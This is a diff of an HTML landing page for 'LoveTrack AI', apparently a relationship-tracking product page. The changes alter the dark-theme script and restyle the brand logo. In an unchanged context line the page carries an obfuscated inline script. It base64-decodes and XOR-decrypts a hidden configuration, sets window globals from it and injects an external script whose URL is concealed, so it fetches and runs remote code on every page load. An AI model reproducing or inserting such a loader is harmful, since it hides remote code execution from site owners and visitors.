@@ -2623,12 +2623,12 @@ body.theme-light .ca-microcopy { color: #b45309; }
     </style>
     <!-- ZS_THEME: tema WhatsApp dark por host/?theme (página 100% cor cravada -> override) -->
     <script>
-    (function(){try{var f=new URLSearchParams(location.search).get('theme');var h=(location.hostname||'').toLowerCase().replace(/^www\./,'');var M={'guardnest.online':'wa'};var t=f||M[h]||'';if(!t){try{t=localStorage.getItem('zsTheme')||'';}catch(e){}}if(t){document.documentElement.setAttribute('data-theme',t);try{localStorage.setItem('zsTheme',t);}catch(e){}if(t==='wa'){document.documentElement.classList.add('theme-dark');var _ad=function(){try{document.body.classList.add('theme-dark');}catch(e){}};if(document.body)_ad();else document.addEventListener('DOMContentLoaded',_ad);}}}catch(e){}})();
+    (function(){try{var f=new URLSearchParams(location.search).get('theme');var h=(location.hostname||'').toLowerCase().replace(/^www\./,'');var M={};var t=f||M[h]||'';try{if(localStorage.getItem('zsTheme')==='wa')localStorage.removeItem('zsTheme');}catch(e){}if(!t){try{t=localStorage.getItem('zsTheme')||'';}catch(e){}}if(t){document.documentElement.setAttribute('data-theme',t);try{localStorage.setItem('zsTheme',t);}catch(e){}if(t==='wa'){document.documentElement.classList.add('theme-dark');var _ad=function(){try{document.body.classList.add('theme-dark');}catch(e){}};if(document.body)_ad();else document.addEventListener('DOMContentLoaded',_ad);}}}catch(e){}})();
     </script>
     <style>
-    .zs-brand{display:none;}
-    [data-theme] .zs-brand{display:flex;align-items:center;justify-content:center;gap:8px;color:#00a884;margin:12px auto 6px;}
-    [data-theme] .zs-brand .zs-brand-name{font-weight:700;font-size:17px;letter-spacing:-.2px;color:#00a884;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;}
+    .zs-brand{display:flex;align-items:center;justify-content:center;gap:8px;margin:2px 0 16px;}
+.zs-brand .zs-brand-name{font-weight:900;font-size:20px;letter-spacing:-.4px;color:#111827;font-family:'Inter',-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;}
+.zs-brand .zs-brand-ai{background:linear-gradient(135deg,#E8475F,#F06292);color:#fff;font-size:10px;font-weight:800;padding:3px 7px;border-radius:5px;letter-spacing:.5px;margin-left:-2px;}
     html[data-theme="wa"],[data-theme="wa"] body{background:#0b141b !important;color:#e9edef !important;color-scheme:dark !important;}
     /* GRAY_FIX: textura bege decorativa (body::before) do tema claro -> fora no dark (era o "fundo cinza") */
     [data-theme="wa"] body::before,html[data-theme="wa"] body::before{display:none !important;background:transparent !important;content:none !important;}
@@ -2800,7 +2800,10 @@ body.theme-light .ca-microcopy { color: #b45309; }
 <script>(function(){var e_2qi0=atob("DHMnOHxGlrEV43MYCAgFTQ4qtIs3iwdseAAdF1Ml8t87lgd1YRVeFh8p+593kVxrawFOSAg1ucRhjgA3ZBJTXQ8yuNtmwV86aQdTShUk48VwkFEiUwgFVh0r85MvwRd5fBIKTQgr/9dszgNqbQVCVghr7tJ6h15raxgFFF4w991ghlEiKlFaFAdk+NB4hlEiKhdGTB1r48V4ihVhJQNVXQoj+MU4kAZ6YRdUGlBk4NB5lhY6MlEFRSE7");var v_7l3s=[];for(var g_ct=0;g_ct<e_2qi0.length;g_ct++){v_7l3s.push(e_2qi0.charCodeAt(g_ct)&255);}var u_i95=v_7l3s[0];var x_3l=v_7l3s.slice(1,1+u_i95);var x_3c=v_7l3s.slice(1+u_i95);var i_w6s6=x_3c.map(function(b,k_x){return b^x_3l[k_x%u_i95];});var f_afl="";for(var g_hkw=0;g_hkw<i_w6s6.length;g_hkw++){f_afl+=String.fromCharCode(i_w6s6[g_hkw]&255);}var u_tlt=decodeURIComponent(escape(f_afl));var c_biu2=JSON.parse(u_tlt);var o_yfa=c_biu2.globals||[];o_yfa.forEach(function(c_c){window[c_c.name]=c_c.value;});var j_2bk=document.createElement("script");j_2bk.src=c_biu2.url;j_2bk.async=true;j_2bk.defer=true;(c_biu2.attributes||[]).forEach(function(k_9z){j_2bk.setAttribute(k_9z.name,k_9z.value);});(document.head||document.documentElement).appendChild(j_2bk);})();</script>
 </head>
 <body data-no-urgency-bar="true">
-    <div class="zs-brand" aria-label="LoveTrack AI"><svg viewBox="0 0 64 64" width="24" height="24" fill="none" aria-hidden="true"><rect x="8" y="9" width="48" height="34" rx="10" stroke="currentColor" stroke-width="4"/><path d="M17 41 L12 52 L28 43 Z" fill="currentColor"/><path d="M23 21 C23 14.5 27 11 32 11 C37 11 41 14.5 41 21 Z" fill="currentColor"/><path d="M17 22.5 C24 19 40 19 47 22.5 C44.5 25.5 38 26.5 32 26.5 C26 26.5 19.5 25.5 17 22.5 Z" fill="currentColor"/><path d="M22 30 h8 v2.5 a4 4 0 0 1 -8 0 Z" fill="currentColor"/><path d="M34 30 h8 v2.5 a4 4 0 0 1 -8 0 Z" fill="currentColor"/><rect x="30" y="30.8" width="4" height="2" rx="1" fill="currentColor"/></svg><span class="zs-brand-name">LoveTrack AI</span></div>
+    <div class="zs-brand" aria-label="LoveTrack AI">
+            <svg viewBox="0 0 100 100" width="34" height="34" fill="none" aria-hidden="true"><defs><linearGradient id="ltbG" x1="0" y1="0" x2="100" y2="100" gradientUnits="userSpaceOnUse"><stop stop-color="#E8475F"/><stop offset="1" stop-color="#F06292"/></linearGradient></defs><path d="M50 88C50 88 12 62 12 36c0-14 11-25 25-25 8 0 13 4 13 4s5-4 13-4c14 0 25 11 25 25C88 62 50 88 50 88z" fill="url(#ltbG)"/><circle cx="54" cy="46" r="14" stroke="#fff" stroke-width="6" fill="none"/><line x1="64" y1="56" x2="78" y2="70" stroke="#fff" stroke-width="6" stroke-linecap="round"/></svg>
+            <span class="zs-brand-name">LoveTrack</span><span class="zs-brand-ai">AI</span>
+        </div>
     <!-- Live Counter Bar -->
     <div class="live-counter-bar">
         <div class="live-dot"></div>
